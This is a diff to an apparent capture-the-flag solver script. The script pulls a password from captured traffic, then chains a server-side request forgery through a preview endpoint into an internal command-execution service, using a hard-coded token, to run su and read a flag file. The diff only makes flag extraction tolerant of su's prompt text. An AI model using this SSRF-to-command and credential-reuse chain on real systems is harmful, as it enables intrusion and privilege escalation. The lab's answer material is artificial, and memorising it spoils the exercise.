@@ -55,7 +55,14 @@ F8=$(echo "$PCAP_BODY" | grep -oE 'HLC\{[a-f0-9]{10}\}')
 check 8 "$F8"
 DOCKWORKER_PW=$(echo "$PCAP_BODY" | sed -n 's/.*dockworker_password=\(.*\)/\1/p' | tr -d '\r')
 
-F9=$(SSH "curl -s --get --data-urlencode \"url=http://127.0.0.1:5001/run?cmd=echo+$DOCKWORKER_PW+|+su+dockworker+-c+'cat+/home/dockworker/flag9.txt'&token=diag-9f3a-internal\" http://localhost:5000/preview")
+# Now that diag.py runs as the unprivileged svc user (not root), `su
+# dockworker` genuinely needs dockworker's password -- and since
+# there's no real tty, su's own "Password:" prompt text rides along in
+# the captured stdout/stderr next to the flag. Extract the flag the
+# same way every other flag check does (grep, not exact match) so that
+# prompt noise doesn't fail the check.
+F9_RAW=$(SSH "curl -s --get --data-urlencode \"url=http://127.0.0.1:5001/run?cmd=echo+$DOCKWORKER_PW+|+su+dockworker+-c+'cat+/home/dockworker/flag9.txt'&token=diag-9f3a-internal\" http://localhost:5000/preview")
+F9=$(echo "$F9_RAW" | grep -oE 'HLC\{[a-f0-9]{10}\}')
 check 9 "$F9"
 
 # Write the privesc payload to a file on the guest first, rather than
